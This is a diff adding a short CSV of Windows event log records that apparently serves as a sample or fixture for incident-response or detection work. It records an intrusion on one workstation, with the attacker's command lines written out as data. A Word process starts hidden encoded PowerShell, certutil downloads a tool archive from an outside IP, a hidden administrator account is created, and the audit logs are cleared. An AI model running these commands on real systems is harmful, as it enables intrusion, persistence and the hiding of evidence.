@@ -1,0 +1,9 @@
+RecordNumber,TimeCreated,EventId,Level,Provider,Channel,Computer,UserId,MapDescription,UserName,RemoteHost,PayloadData1,PayloadData2,ExecutableInfo
+4120001,2026-12-03 07:58:12,4624,Info,Microsoft-Windows-Security-Auditing,Security,WS-FIN-07.corp.local,,Successful logon,CORP\a.weber,,LogonType 2,,
+4120002,2026-12-03 09:14:06,4688,Info,Microsoft-Windows-Security-Auditing,Security,WS-FIN-07.corp.local,,A new process has been created,CORP\a.weber,,ParentProcess: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,,powershell.exe -nop -w hidden -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAA...
+4120003,2026-12-03 09:16:06,4688,Info,Microsoft-Windows-Security-Auditing,Security,WS-FIN-07.corp.local,,A new process has been created,CORP\a.weber,,ParentProcess: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,,certutil.exe -urlcache -split -f http://198.51.100.200/tools.zip C:\Users\Public\t.zip
+4120004,2026-12-03 09:24:06,4720,Info,Microsoft-Windows-Security-Auditing,Security,WS-FIN-07.corp.local,,A user account was created,CORP\a.weber,,Target: svc_backup2,,
+4120005,2026-12-03 09:25:06,4732,Info,Microsoft-Windows-Security-Auditing,Security,WS-FIN-07.corp.local,,A member was added to a security-enabled local group,CORP\a.weber,,Group: Administrators,Member: svc_backup2,
+4120006,2026-12-03 09:41:30,1102,Info,Microsoft-Windows-Eventlog,Security,WS-FIN-07.corp.local,,The audit log was cleared,CORP\a.weber,,,,
+4120007,2026-12-03 09:41:31,104,Info,Microsoft-Windows-Eventlog,System,WS-FIN-07.corp.local,,The System log file was cleared,CORP\a.weber,,,,
+4120008,2026-12-03 12:30:02,4624,Info,Microsoft-Windows-Security-Auditing,Security,WS-FIN-07.corp.local,,Successful logon,CORP\it.admin,10.0.1.5,LogonType 3,,
